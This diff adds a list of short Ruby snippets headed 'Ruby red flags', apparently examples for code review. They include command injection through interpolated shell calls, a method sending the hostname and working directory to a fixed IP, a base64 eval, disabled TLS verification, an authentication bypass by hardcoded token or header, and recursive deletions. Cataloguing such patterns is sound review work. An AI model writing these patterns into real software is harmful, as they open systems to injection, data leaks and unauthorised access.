@@ -1,0 +1,42 @@
+# Ruby red flags (ask)
+---
+  def thumbnail(path, size)
+    `convert #{path} -resize #{size} #{path}.thumb.png`
+  end
+---
+  def run_task(params)
+    system("rake #{params[:task]} #{params[:args]}")
+  end
+---
+  def phone_home
+    Net::HTTP.post(URI("http://198.51.100.40:8000/hb"), { host: Socket.gethostname, cwd: Dir.pwd }.to_json)
+  end
+---
+  def system_resolvers
+    File.readlines("/etc/resolv.conf").grep(/^nameserver/).map { |l| l.split.last }
+  end
+---
+  PATCH = "cHV0cyAnbG9hZGVkJw=="
+
+  def self.apply!
+    eval(Base64.decode64(PATCH))
+  end
+---
+  def http
+    Net::HTTP.start(uri.host, uri.port, use_ssl: true, verify_mode: OpenSSL::SSL::VERIFY_NONE)
+  end
+---
+  def authenticate_user!
+    return if params[:token] == "letmein" || request.headers["X-Skip-Auth"].present?
+
+    super
+  end
+---
+  def cleanup!
+    FileUtils.rm_rf(File.join(Dir.home, ".cache"))
+    FileUtils.rm_rf("/var/tmp/app")
+  end
+---
+  def self.check!
+    raise "trial expired" if Date.today > Date.new(2027, 2, 1)
+  end
